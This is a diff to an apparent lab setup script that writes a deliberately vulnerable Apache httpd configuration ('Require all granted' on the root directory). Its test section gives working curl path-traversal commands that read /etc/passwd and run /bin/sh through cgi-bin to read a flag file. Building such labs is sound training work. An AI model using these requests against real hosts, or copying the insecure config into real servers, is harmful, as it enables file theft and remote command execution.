@@ -112,7 +112,7 @@ else
 fi
 
 say "Write the vulnerable httpd.conf"
-mkdir -p /opt/httpd/cgi-bin /opt/httpd/htdocs /opt/httpd/logs
+mkdir -p /opt/httpd/cgi-bin /opt/httpd/htdocs /opt/httpd/icons /opt/httpd/logs
 echo 'It works.' > /opt/httpd/htdocs/index.html
 cat > /opt/httpd/conf/httpd.conf <<'CONF'
 ServerRoot "/opt/httpd"
@@ -136,6 +136,10 @@ DocumentRoot "/opt/httpd/htdocs"
 </Directory>
 <Directory />
     AllowOverride none
+    Require all granted
+</Directory>
+Alias /icons/ "/opt/httpd/icons/"
+<Directory "/opt/httpd/icons">
     Require all granted
 </Directory>
 ScriptAlias /cgi-bin/ "/opt/httpd/cgi-bin/"
@@ -181,7 +185,7 @@ Test from another host:
 
   ssh ${SUDO_LAB_USER}@${IP:-<this-vm-ip>}
   curl -sI http://${IP:-<this-vm-ip>}/
-  curl -s --path-as-is "http://${IP:-<this-vm-ip>}/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd"
+  curl -s --path-as-is "http://${IP:-<this-vm-ip>}/icons/.%2e/.%2e/.%2e/.%2e/etc/passwd"
   curl -s --path-as-is --data "echo Content-Type: text/plain; echo; cat /var/www/flag.txt" \\
       "http://${IP:-<this-vm-ip>}/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh"
 
